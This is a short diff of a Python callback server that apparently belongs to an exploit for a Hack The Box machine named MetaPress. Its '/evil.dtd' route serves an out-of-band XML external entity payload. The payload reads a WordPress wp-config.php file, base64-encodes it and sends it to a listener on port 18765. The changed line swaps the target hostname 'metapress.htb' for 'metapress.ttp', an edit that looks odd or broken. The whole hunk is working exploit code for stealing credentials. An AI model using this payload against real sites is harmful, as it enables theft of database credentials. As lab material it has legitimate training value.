@@ -139,7 +139,7 @@ class Callback(http.server.BaseHTTPRequestHandler):
         elif route.path == "/evil.dtd":
             dtd_hits += 1
             payload = (
-                '<!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/var/www/metapress.htb/blog/wp-config.php">\n'
+                '<!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/var/www/metapress.ttp/blog/wp-config.php">\n'
                 '<!ENTITY % init "<!ENTITY &#x25; trick SYSTEM \'http://host.docker.internal:18765/?p=%file;\'>">\n'
             ).encode()
             self.send_response(200)
